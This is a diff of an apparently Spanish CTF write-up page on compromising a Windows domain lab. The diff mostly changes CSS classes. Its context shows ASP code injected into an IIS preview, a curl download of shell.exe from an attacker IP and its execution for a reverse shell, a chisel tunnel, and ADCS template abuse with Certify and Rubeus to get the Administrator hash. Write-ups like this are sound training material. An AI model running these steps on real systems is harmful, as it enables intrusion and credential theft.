@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -212,7 +211,7 @@ ID           Response   Lines    Word       Chars       Payload
 <br><h3 class="post-title">Access - webserver01$</h3><br>
 
 <p class="plain-text">Algo a probar ya que corre un <code class="language-plaintext highlighter-rouge">IIS</code> por detras es inyectar codigo <code class="language-plaintext highlighter-rouge">asp</code> ya que al ser reflejado en la preview puede que lo interprete y nos ejecute un comando</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="vb"><div class="highlight"><pre class="highlight">
 <code><span class="p"><%
   </span><span class="na">Response</span><span class="p">.</span><span class="no">Write</span><span class="p">(</span><span class="no">CreateObject</span><span class="p">(</span><span class="s">"WScript.Shell"</span><span class="p">).exec(</span><span class="s">"whoami"</span><span class="p">).StdOut.ReadAll)  
 %></span>
@@ -239,13 +238,13 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora simplemente como codigo <code class="language-plaintext highlighter-rouge">asp</code> enviamos un payload que descargue el <code class="language-plaintext highlighter-rouge">exe</code> malicioso en la maquina victima y otro que lo ejecute para que nos envie la shell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="vb"><div class="highlight"><pre class="highlight">
 <code><span class="p"><%
   </span><span class="no">CreateObject</span><span class="p">(</span><span class="s">"WScript.Shell"</span><span class="p">).exec(</span><span class="s">"curl 10.10.14.10/shell.exe -o C:\ProgramData\shell.exe"</span><span class="p">)  
 %></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="vb"><div class="highlight"><pre class="highlight">
 <code><span class="p"><%
   </span><span class="no">CreateObject</span><span class="p">(</span><span class="s">"WScript.Shell"</span><span class="p">).exec(</span><span class="s">"cmd /c C:\ProgramData\shell.exe"</span><span class="p">)  
 %></span>
@@ -270,7 +269,7 @@ PS C:\windows\system32\inetsrv></span>
 <br><h3 class="post-title">Access - localadmin</h3><br>
 
 <p class="plain-text">En el escritorio del usuario <code class="language-plaintext highlighter-rouge">Administrator</code> en lugar de una flag nos encontramos un archivo llamado <code class="language-plaintext highlighter-rouge">req.txt</code>, al leerlo nos damos cuenta que es un <code class="language-plaintext highlighter-rouge">certificado</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Desktop> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\Administrator\Desktop
@@ -316,7 +315,7 @@ Certificate Request:
 </code></pre></div></div><br>
 
 <p class="plain-text">Tal vez hay mas equipos, al hacer un <code class="language-plaintext highlighter-rouge">ipconfig</code> podemos ver nuestra interfaz de red que tiene el segmento <code class="language-plaintext highlighter-rouge">172.21.*.*</code> donde la puerta de entrada es la <code class="language-plaintext highlighter-rouge">.48.1</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Desktop> </span><span class="am">ipconfig</span><span class="p">
 
 Windows IP Configuration
@@ -338,7 +337,7 @@ PS C:\Users\Administrator\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">chisel</code> creamos un tunel de tipo <code class="language-plaintext highlighter-rouge">socks</code> para cuando una petición se envie al puerto <code class="language-plaintext highlighter-rouge">1080</code> local logre tener alcance y conectividad con los demas equipos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">curl </span><span class="p">10.10.14.10/chisel.exe </span><span class="c1">-o </span><span class="p">chisel.exe
 PS C:\ProgramData></span><span class="am"> .\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:socks  </span>
 </code></pre></div></div><br>
@@ -575,7 +574,7 @@ PS C:\Windows\System32></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Entre los recursos smb podiamos ver <code class="language-plaintext highlighter-rouge">CertEnroll</code> que pertenece a los servicios de ADCS, usando <a href="https://github.com/GhostPack/Certify">Certify</a> podemos buscar templates vulnerables para el usuario actual</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\Certify.exe </span><span class="p">find /vulnerable /currentuser
 
    _____          _   _  __
@@ -653,7 +652,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Encontramos el template <code class="language-plaintext highlighter-rouge">Web</code> vulnerable para el ca <code class="language-plaintext highlighter-rouge">windcorp-CA</code>, podemos explotarlo ya que como Owner tiene al grupo <code class="language-plaintext highlighter-rouge">webdevelopers</code> al que pertenecemos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">DiegoCruz | </span><span class="am">Select </span><span class="p">Name  
 
 Name         
@@ -665,11 +664,11 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podriamos usar el modulo <a href="https://github.com/cfalta/PoshADCS/blob/master/ADCS.ps1">ADCS.ps1</a> sin embargo hay un problema con el <code class="language-plaintext highlighter-rouge">UPN</code> y es que los UPN de todos los usuarios tienen errores como diegocruz que tiene <code class="language-plaintext highlighter-rouge">.thm</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ps"><div class="highlight"><pre class="highlight">
 <code><span class="p">$TargetUPN </span><span class="o">= </span><span class="p">$user.userprincipalname</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-DomainUser </span><span class="p">DiegoCruz | </span><span class="am">Select </span><span class="p">UserPrincipalName  
 
 userprincipalname       
@@ -680,11 +679,11 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El de <code class="language-plaintext highlighter-rouge">Administrator</code> tampoco esta funcional asi que en lugar del <code class="language-plaintext highlighter-rouge">UPN</code> usaremos el <code class="language-plaintext highlighter-rouge">samaccountname</code> que siempre contiene solo el nombre de usuario sin errores</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ps"><div class="highlight"><pre class="highlight">
 <code><span class="p">$TargetUPN </span><span class="o">=</span><span class="p"> $user.samaccountname</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-DomainUser </span><span class="p">DiegoCruz | </span><span class="am">Select </span><span class="p">SamAccountName  
 
 samaccountname      
@@ -695,7 +694,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez modificado descargamos e importamos el modulo además del <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView</a></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">curl </span><span class="p">10.10.14.10/PowerView.ps1 </span><span class="c1">-o </span><span class="p">PowerView.ps1  
 PS C:\ProgramData> </span><span class="am">curl </span><span class="p">10.10.14.10/ADCS.ps1 </span><span class="c1">-o </span><span class="p">ADCS.ps1
 PS C:\ProgramData> </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1
@@ -704,13 +703,13 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora con la funcion de <code class="language-plaintext highlighter-rouge">ADCS.ps1</code> generamos la solicitud de certificado a la CA pasandole el <code class="language-plaintext highlighter-rouge">template</code> vulnerable y el usuario objetivo que sera <code class="language-plaintext highlighter-rouge">Administrator</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-SmartCardCertificate </span><span class="c1">-Identity </span><span class="p">Administrator </span><span class="c1">-TemplateName </span><span class="p">Web</span><span class="c1"> -NoSmartCard  </span><span class="p">
 PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Después de hacer eso en los <code class="language-plaintext highlighter-rouge">certificados</code> del usuario actual aparecera uno nuevo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">dir </span><span class="p">Cert:\CurrentUser\My
 
    PSParentPath: Microsoft.PowerShell.Security\Certificate::CurrentUser\My  
@@ -723,7 +722,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente con <a href="https://github.com/GhostPack/Rubeus">Rubeus</a> podemos pedir un <code class="language-plaintext highlighter-rouge">TGT</code> como el usuario <code class="language-plaintext highlighter-rouge">Administrator</code> aprovechando el certificado que obtuvimos y con <code class="language-plaintext highlighter-rouge">/getcredentials</code> vemos su hash</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\Rubeus.exe </span><span class="p">asktgt /user:Administrator /certificate:18592151042BBBA86D2BDEEAD0D925319617AA34 /getcredentials  
 
    ______        _
